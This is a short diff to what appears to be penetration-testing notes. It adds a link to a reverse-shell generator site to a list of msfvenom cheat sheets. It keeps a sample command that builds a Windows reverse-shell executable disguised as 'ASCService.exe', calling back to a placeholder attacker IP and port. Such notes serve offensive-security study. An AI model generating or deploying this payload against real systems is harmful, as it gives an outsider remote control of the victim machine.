@@ -1,5 +1,7 @@
 # Cheat Sheet
 https://redteamtutorials.com/2018/10/24/msfvenom-cheatsheet/
+# Or better
+https://www.revshells.com/
 
 # Samples
 * `msfvenom -p windows/shell_reverse_tcp LHOST=[IP] LPORT=[PORT] -f exe -o ASCService.exe`
